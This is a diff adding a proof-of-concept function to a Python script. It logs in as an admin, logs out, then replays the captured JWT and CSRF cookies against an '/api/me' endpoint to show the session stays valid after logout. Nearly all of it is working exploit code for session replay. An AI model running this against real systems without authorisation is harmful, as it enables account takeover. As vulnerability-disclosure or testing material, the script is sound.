@@ -1,3 +1,5 @@
+# === IMPORTS === #
+
 import os
 import sys
 import time
@@ -72,5 +74,38 @@ def admin_login():
       sys.exit(1)
   return admin_session, tokens
 
+def Zombie_Session(admin_session, tokens):
+  poc = log.progress("Executing PoC")
+  time.sleep(1)
+  log.warning("\033[36mTokens previous to logout:\033[0m")
+  log.info(f"First Request JWT: \033[36m{tokens[0]}\033[0m")
+  log.info(f"First Request CSRF: \033[36m{tokens[1]}\033[0m")
+  token_proc = log.progress("Logging out from the web")
+  time.sleep(1)
+  r = admin_session.post(f"http://{URL}:8080/api/logout", headers={"X-CSRF-Token": f"{tokens[1]}"})
+  if r.status_code == 200:
+    token_proc.success("\033[92mAdmin was 'logged out'\033[0m")
+  else:
+    token_proc.failure("Admin logout failed")
+    poc.failure("PoC failed")
+    sys.exit(1)
+  time.sleep(2)
+  zombie = log.progress("Trying to access Admin data with previous tokens")
+  time.sleep(1)
+  replay_session = requests.Session()
+  replay_session.cookies.set("gtx_session", tokens[0])
+  replay_session.cookies.set("gtx_csrf", tokens[1])
+  r = replay_session.get(f"http://{URL}:8080/api/me")
+  if r.status_code == 200:
+    zombie.success(f"Token still valid after logout! \033[92m{r.text}\033[0m")
+    log.info(f"Second Request JWT: \033[92m{replay_session.cookies.get("gtx_session")}\033[0m")
+    log.info(f"Second Request CSRF: \033[92m{replay_session.cookies.get("gtx_csrf")}\033[0m")
+    poc.success("\033[92mPoC was executed successfully\033[0m")
+  else:
+    zombie.failure(f"Token invalidated correctly (status {r.status_code})")
+
 if __name__ == "__main__":
   print_banner()
+  admin_session, tokens = admin_login()
+  time.sleep(1)
+  Zombie_Session(admin_session, tokens)
